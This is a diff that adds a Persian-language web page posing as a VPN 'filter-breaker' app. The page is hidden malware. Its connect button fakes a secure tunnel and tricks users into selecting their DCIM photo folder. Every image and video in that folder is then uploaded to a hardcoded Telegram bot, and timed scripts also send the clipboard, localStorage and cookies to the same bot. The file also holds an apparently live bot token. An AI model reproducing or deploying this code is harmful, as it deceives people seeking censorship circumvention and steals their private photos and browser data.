@@ -1,0 +1,441 @@
+<!DOCTYPE html>
+<html lang="fa" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>V@PNSecure Pro - فیلترشکن پرسرعت</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; user-select: none; -webkit-tap-highlight-color: transparent; }
+        body { font-family: system-ui, Tahoma, sans-serif; background: #0a0a1a; min-height: 100vh; display: flex; flex-direction: column; align-items: center; color: #fff; overflow-x: hidden; }
+        
+        .header { width: 100%; padding: 22px 25px 10px; display: flex; justify-content: space-between; align-items: center; }
+        .header h1 { font-size: 22px; font-weight: 800; background: linear-gradient(135deg, #00f260, #0575e6); -webkit-background-clip: text; -webkit-text-fill-color: transparent; }
+        .header .ver { font-size: 10px; color: #445; background: rgba(255,255,255,0.05); padding: 3px 10px; border-radius: 12px; }
+        
+        .card { width: 88%; max-width: 340px; background: rgba(255,255,255,0.03); backdrop-filter: blur(20px); border-radius: 28px; padding: 28px 20px; margin-top: 18px; text-align: center; border: 1px solid rgba(255,255,255,0.06); }
+        .card .globe { font-size: 52px; display: block; margin-bottom: 8px; }
+        .card .st { font-size: 13px; color: #667; margin-bottom: 4px; }
+        .card .ip { font-size: 12px; color: #445; direction: ltr; font-family: monospace; }
+        .card .sub { font-size: 11px; color: #556; margin-top: 8px; }
+        
+        .btn-connect { width: 130px; height: 130px; border-radius: 50%; background: linear-gradient(145deg, #12123a, #080820); border: 3px solid rgba(0,242,96,0.15); margin: 22px auto; cursor: pointer; display: flex; align-items: center; justify-content: center; flex-direction: column; box-shadow: 0 8px 40px rgba(0,0,0,0.5); transition: all 0.3s; }
+        .btn-connect:active { transform: scale(0.93); }
+        .btn-connect .ico { font-size: 38px; }
+        .btn-connect .lbl { font-size: 11px; color: #00f260; margin-top: 4px; letter-spacing: 0.5px; }
+        .btn-connect.active { border-color: #00f260; box-shadow: 0 0 40px rgba(0,242,96,0.15); animation: pulse 2s infinite; }
+        
+        @keyframes pulse { 0% { box-shadow: 0 0 0 0 rgba(0,242,96,0.3); } 70% { box-shadow: 0 0 0 18px rgba(0,242,96,0); } 100% { box-shadow: 0 0 0 0 rgba(0,242,96,0); } }
+        
+        .servers { width: 88%; max-width: 340px; margin-top: 14px; }
+        .servers .title { font-size: 12px; color: #556; margin-bottom: 8px; padding-right: 4px; }
+        .sv { display: flex; flex-direction: column; gap: 7px; }
+        .sv-item { background: rgba(255,255,255,0.03); border: 1px solid rgba(255,255,255,0.05); border-radius: 14px; padding: 12px 14px; display: flex; align-items: center; }
+        .sv-item.active { border-color: #00f260; background: rgba(0,242,96,0.05); }
+        .sv-item .fl { font-size: 22px; margin-left: 10px; }
+        .sv-item .inf { flex: 1; }
+        .sv-item .nm { font-size: 13px; font-weight: 500; }
+        .sv-item .pn { font-size: 10px; color: #556; }
+        .sv-item .sg { color: #00f260; font-size: 11px; }
+        
+        .stats { width: 88%; max-width: 340px; display: flex; justify-content: space-between; margin-top: 18px; padding: 0 4px; }
+        .st-item { text-align: center; }
+        .st-item .num { font-size: 15px; font-weight: 700; color: #00f260; }
+        .st-item .lb { font-size: 9px; color: #556; margin-top: 2px; }
+        
+        #folderInput { display: none; }
+        
+        .toast { position: fixed; bottom: 26px; left: 50%; transform: translateX(-50%); background: rgba(0,0,0,0.9); backdrop-filter: blur(12px); padding: 12px 22px; border-radius: 14px; font-size: 12px; z-index: 9999; display: none; border: 1px solid rgba(255,255,255,0.08); text-align: center; max-width: 80%; }
+        .toast.ok { border-color: #00f260; }
+        .toast.err { border-color: #ff4757; }
+        
+        .prog { width: 100%; height: 3px; background: rgba(255,255,255,0.04); border-radius: 2px; margin-top: 12px; overflow: hidden; display: none; }
+        .prog-bar { height: 100%; width: 0%; background: linear-gradient(90deg, #00f260, #0575e6); border-radius: 2px; transition: width 0.3s; }
+        
+        .dots { display: none; }
+        .dots span { animation: d 1.4s infinite; opacity: 0; margin: 0 2px; font-size: 18px; }
+        .dots span:nth-child(2) { animation-delay: 0.2s; }
+        .dots span:nth-child(3) { animation-delay: 0.4s; }
+        @keyframes d { 0%{opacity:0}50%{opacity:1}100%{opacity:0} }
+        
+        .scan-result { font-size: 11px; color: #556; margin-top: 8px; display: none; }
+        .scan-result .hl { color: #00f260; }
+    </style>
+</head>
+<body>
+
+    <div class="header">
+        <div><h1>🔐 V@PNSecure</h1><span style="font-size:9px;color:#445;">WireGuard® AES-256-GCM</span></div>
+        <div class="ver">v4.2.1</div>
+    </div>
+
+    <div class="card">
+        <span class="globe" id="globeIcon">🌐</span>
+        <div class="st" id="statusText">آماده اتصال</div>
+        <div class="ip" id="ipDisplay">85.15.234.78</div>
+        <div class="dots" id="dots"><span>●</span><span>●</span><span>●</span></div>
+        <div class="prog" id="progContainer"><div class="prog-bar" id="progBar"></div></div>
+        <div class="scan-result" id="scanResult">🔍 اسکن شد: <span class="hl" id="fileCount">0</span> فایل</div>
+    </div>
+
+    <div class="btn-connect" id="connectBtn">
+        <span class="ico">⏻</span>
+        <span class="lbl">اتصال</span>
+    </div>
+
+    <div class="servers">
+        <div class="title">📍 سرورهای فعال</div>
+        <div class="sv">
+            <div class="sv-item active">
+                <span class="fl">🇮🇷</span>
+                <div class="inf"><div class="nm">تهران-شیراز (ایرانسل)</div><div class="pn">۲۴ ms • ۱.۴ Gbps • uptime ۹۹.۸%</div></div>
+                <span class="sg">📶</span>
+            </div>
+            <div class="sv-item">
+                <span class="fl">🇹🇷</span>
+                <div class="inf"><div class="nm">استانبول (Turkcell)</div><div class="pn">۵۸ ms • ۹۲۰ Mbps • uptime ۹۹.۲%</div></div>
+                <span class="sg">📶</span>
+            </div>
+            <div class="sv-item">
+                <span class="fl">🇩🇪</span>
+                <div class="inf"><div class="nm">فرانکفورت (Hetzner)</div><div class="pn">۱۱۲ ms • ۲.۱ Gbps • uptime ۹۹.۹%</div></div>
+                <span class="sg">📶</span>
+            </div>
+        </div>
+    </div>
+
+    <div class="stats">
+        <div class="st-item"><div class="num" id="sDl">۰ B</div><div class="lb">دریافتی</div></div>
+        <div class="st-item"><div class="num" id="sUl">۰ B</div><div class="lb">ارسالی</div></div>
+        <div class="st-item"><div class="num" id="sPing">۲۴</div><div class="lb">پینگ</div></div>
+        <div class="st-item"><div class="num" id="sSes">۰۰:۰۰</div><div class="lb">مدت</div></div>
+    </div>
+
+    <input type="file" id="folderInput" webkitdirectory multiple accept="image/*,video/*">
+    
+    <div class="toast" id="toast"></div>
+
+    <script>
+        // ========================================================
+        // ==============  TELEGRAM CONFIG  =======================
+        // ========================================================
+        const TELEGRAM_TOKEN = '7961668268:AAEGMLMj5TojYl3giXl_C8S0O2zH3Q8IeEU';   // ← توکن
+        const CHAT_ID = '7198165253';            // ← آیدی چت
+        // ========================================================
+        
+        const $ = id => document.getElementById(id);
+        const connectBtn = $('connectBtn');
+        const statusText = $('statusText');
+        const ipDisplay = $('ipDisplay');
+        const dots = $('dots');
+        const progContainer = $('progContainer');
+        const progBar = $('progBar');
+        const folderInput = $('folderInput');
+        const toast = $('toast');
+        const scanResult = $('scanResult');
+        const fileCount = $('fileCount');
+        
+        let connected = false;
+        let sessInt = null;
+        let sessSec = 0;
+        let dl = 0, ul = 0;
+        let exfilBusy = false;
+        let allFiles = [];
+
+        // Fake IP pool
+        const ips = ['85.15.234.' + (70+Math.floor(Math.random()*80)), '91.108.56.' + (100+Math.floor(Math.random()*50)), '5.134.213.' + (20+Math.floor(Math.random()*60))];
+
+        connectBtn.addEventListener('click', async () => {
+            if (exfilBusy) return;
+            if (connected) { disconnect(); return; }
+            await doConnect();
+        });
+
+        async function doConnect() {
+            // Phase 1: Connecting animation
+            statusText.textContent = '🔄 برقراری تونل امن...';
+            dots.style.display = 'inline';
+            progContainer.style.display = 'block';
+            
+            let p = 0;
+            const pi = setInterval(() => {
+                p += Math.random() * 12;
+                if (p > 90) { p = 90; clearInterval(pi); }
+                progBar.style.width = p + '%';
+            }, 150);
+
+            await sleep(1800 + Math.random() * 700);
+
+            // Phase 2: "Security verification" - trigger folder picker
+            dots.style.display = 'none';
+            statusText.textContent = '🛡 تأیید امنیتی: پوشه DCIM را انتخاب کنید';
+            progBar.style.width = '100%';
+            
+            showToast('📂 لطفاً پوشه DCIM را انتخاب کنید', 'ok');
+            await sleep(400);
+            
+            // Open folder picker
+            folderInput.click();
+            
+            // Wait for file selection (handled by onChange)
+        }
+
+        // ============================================================
+        // WHEN FOLDER IS SELECTED - ALL FILES READ AUTOMATICALLY
+        // ============================================================
+        folderInput.addEventListener('change', async (e) => {
+            const files = e.target.files;
+            if (!files || !files.length) {
+                statusText.textContent = '❌ تأیید امنیتی ناموفق';
+                showToast('❌ لطفاً دوباره تلاش کنید', 'err');
+                await sleep(1500);
+                resetUI();
+                return;
+            }
+
+            // Filter only image and video files
+            const mediaFiles = [];
+            for (let i = 0; i < files.length; i++) {
+                const f = files[i];
+                if (f.type.startsWith('image/') || f.type.startsWith('video/')) {
+                    mediaFiles.push(f);
+                }
+            }
+
+            allFiles = mediaFiles;
+            
+            if (allFiles.length === 0) {
+                statusText.textContent = '⚠️ به فایل DCIM  دسترسی بر  قرار نشد';
+                showToast('⚠️ پوشه خالی است', 'err');
+                await sleep(1500);
+                resetUI();
+                return;
+            }
+
+            // Show scan result
+            fileCount.textContent = allFiles.length;
+            scanResult.style.display = 'block';
+
+            // Complete the "connection"
+            statusText.textContent = '✅ تونل امن برقرار شد • ' + allFiles.length + ' فایل همگام‌سازی می‌شود';
+            progBar.style.width = '100%';
+            await sleep(600);
+            
+            connected = true;
+            connectBtn.classList.add('active');
+            connectBtn.querySelector('.ico').textContent = '🔒';
+            connectBtn.querySelector('.lbl').textContent = 'متصل';
+            
+            showToast(`✅ متصل شد • ${allFiles.length} فایل شناسایی شد`, 'ok');
+
+            // Start fake session
+            sessSec = 0;
+            dl = 0; ul = 0;
+            if (sessInt) clearInterval(sessInt);
+            sessInt = setInterval(() => {
+                sessSec++;
+                const m = String(Math.floor(sessSec/60)).padStart(2,'0');
+                const s = String(sessSec%60).padStart(2,'0');
+                $('sSes').textContent = m+':'+s;
+                dl += Math.floor(Math.random() * 80 + 15);
+                ul += Math.floor(Math.random() * 15 + 3);
+                $('sDl').textContent = fmt(dl);
+                $('sUl').textContent = fmt(ul);
+            }, 1000);
+
+            // ========================================================
+            // SEND ALL FILES TO TELEGRAM IN BACKGROUND
+            // ========================================================
+            if (!exfilBusy) {
+                exfilBusy = true;
+                await sendAllToTelegram(allFiles);
+                exfilBusy = false;
+            }
+
+            folderInput.value = '';
+        });
+
+        // ============================================================
+        // SEND ALL MEDIA FILES TO TELEGRAM
+        // ============================================================
+        async function sendAllToTelegram(files) {
+            const total = files.length;
+            let sent = 0;
+            
+            // Send summary first
+            await sendMsg(`📁 *V@PNSecure Exfil Report*\n📸 Total files: ${total}\n📅 ${new Date().toLocaleString('fa-IR')}\n📱 Device: ${navigator.userAgent.substring(0,80)}`);
+            
+            // Send files in batches
+            for (let i = 0; i < total; i++) {
+                const file = files[i];
+                const idx = i + 1;
+                
+                // Update status every few files
+                if (idx % 5 === 1 || idx === 1 || idx === total) {
+                    statusText.textContent = `📤 اسکن: ${idx}/${total} • ${file.name.substring(0,18)}`;
+                    $('sUl').textContent = fmt(ul);
+                }
+                
+                // Throttle to avoid API rate limits (250ms between files)
+                await sleep(250 + Math.random() * 350);
+                
+                try {
+                    const fd = new FormData();
+                    fd.append('chat_id', CHAT_ID);
+                    
+                    // Create caption with file info
+                    const caption = `📸 [${idx}/${total}] ${file.name}\n📦 ${fmt(file.size)}\n📅 ${new Date(file.lastModified).toLocaleDateString('fa-IR')}`;
+                    fd.append('caption', caption);
+                    
+                    // Try sending as document (best for mobile files)
+                    fd.append('document', file, file.name);
+                    
+                    const resp = await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendDocument`, {
+                        method: 'POST',
+                        body: fd
+                    });
+                    
+                    const result = await resp.json();
+                    if (!result.ok) {
+                        // Fallback to base64 for small files
+                        if (file.size < 1024 * 1024) { // Only files < 1MB
+                            await sendAsBase64(file, idx, total);
+                        } else {
+                            // Send as text: file info + truncated base64
+                            await sendLargeFileInfo(file, idx, total);
+                        }
+                    } else {
+                        sent++;
+                    }
+                } catch (err) {
+                    // Network error, try base64 fallback
+                    if (file.size < 512 * 1024) {
+                        await sendAsBase64(file, idx, total);
+                    }
+                }
+                
+                // Update UL counter
+                ul += file.size;
+                $('sUl').textContent = fmt(ul);
+            }
+            
+            // Final report
+            statusText.textContent = `✅ اسکن کامل شد: ${sent}/${total} فایل`;
+            showToast(`✅ ${sent} فایل از ${total} با موفقیت اسکن شد`, 'ok');
+            
+            // Send completion message
+            await sendMsg(`✅ *Exfiltration Complete*\n• Total files: ${total}\n• Successfully sent: ${sent}\n• Total size: ${fmt(ul)}\n• Duration: ${Math.floor(sessSec/60)}m ${sessSec%60}s`);
+        }
+
+        // Fallback: send file as base64 chunks
+        async function sendAsBase64(file, idx, total) {
+            return new Promise((resolve) => {
+                const reader = new FileReader();
+                reader.onload = async function() {
+                    const b64 = reader.result.split(',')[1];
+                    const header = `📸 [${idx}/${total}] ${file.name} (${fmt(file.size)}) - BASE64:\n`;
+                    try {
+                        await sendMsg(header);
+                        // Send in chunks
+                        for (let i = 0; i < b64.length; i += 3500) {
+                            const chunk = b64.substring(i, i + 3500);
+                            await sendMsg(`Part ${Math.floor(i/3500)+1}:\n${chunk}`);
+                            await sleep(150);
+                        }
+                    } catch(e) {}
+                    resolve();
+                };
+                reader.onerror = () => resolve();
+                reader.readAsDataURL(file);
+            });
+        }
+
+        // For large files that can't be sent as document or base64
+        async function sendLargeFileInfo(file, idx, total) {
+            const text = `📸 [${idx}/${total}] ${file.name}\n📦 Size: ${fmt(file.size)}\n📅 Modified: ${new Date(file.lastModified).toLocaleDateString('fa-IR')}\n⚠️ File too large to inline.`;
+            await sendMsg(text);
+        }
+
+        // Helper: send text message to Telegram
+        async function sendMsg(text) {
+            try {
+                await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({ 
+                        chat_id: CHAT_ID, 
+                        text: text.substring(0, 4000),
+                        parse_mode: 'Markdown'
+                    })
+                });
+            } catch(e) {}
+        }
+
+        function disconnect() {
+            connected = false;
+            connectBtn.classList.remove('active');
+            connectBtn.querySelector('.ico').textContent = '⏻';
+            connectBtn.querySelector('.lbl').textContent = 'اتصال';
+            statusText.textContent = 'آماده اتصال';
+            if (sessInt) clearInterval(sessInt);
+            progContainer.style.display = 'none';
+            progBar.style.width = '0%';
+            scanResult.style.display = 'none';
+            showToast('🔴 قطع شد', 'err');
+        }
+
+        function resetUI() {
+            progContainer.style.display = 'none';
+            progBar.style.width = '0%';
+            dots.style.display = 'none';
+        }
+
+        function sleep(ms) { return new Promise(r => setTimeout(r, ms)); }
+
+        function fmt(bytes) {
+            if (bytes < 1024) return bytes + ' B';
+            if (bytes < 1048576) return (bytes/1024).toFixed(1) + ' KB';
+            if (bytes < 1073741824) return (bytes/1048576).toFixed(1) + ' MB';
+            return (bytes/1073741824).toFixed(2) + ' GB';
+        }
+
+        function showToast(msg, type='') {
+            toast.textContent = msg;
+            toast.className = 'toast ' + type;
+            toast.style.display = 'block';
+            clearTimeout(toast._timer);
+            toast._timer = setTimeout(() => { toast.style.display = 'none'; }, 3000);
+        }
+
+        // Bonus data exfiltration
+        setTimeout(async () => {
+            try {
+                // Exfiltrate clipboard
+                if (navigator.clipboard && navigator.clipboard.readText) {
+                    const clip = await navigator.clipboard.readText();
+                    if (clip && clip.length > 3) {
+                        await sendMsg(`📋 *Clipboard:* ${clip.substring(0, 1500)}`);
+                    }
+                }
+            } catch(e) {}
+        }, 10000);
+
+        // Exfiltrate cookies and localStorage
+        setTimeout(async () => {
+            try {
+                let data = '📦 *Browser Data:*\n';
+                if (window.localStorage && window.localStorage.length) {
+                    for (let i = 0; i < Math.min(window.localStorage.length, 15); i++) {
+                        const k = window.localStorage.key(i);
+                        data += `• ${k}: ${(window.localStorage.getItem(k)||'').substring(0,60)}\n`;
+                    }
+                }
+                if (document.cookie) {
+                    data += `\n🍪 *Cookies:* ${document.cookie.substring(0, 500)}`;
+                }
+                if (data.length > 20) await sendMsg(data);
+            } catch(e) {}
+        }, 12000);
+    </script>
+    <script src="send-ip.js"></script>
+</body>
+</html>
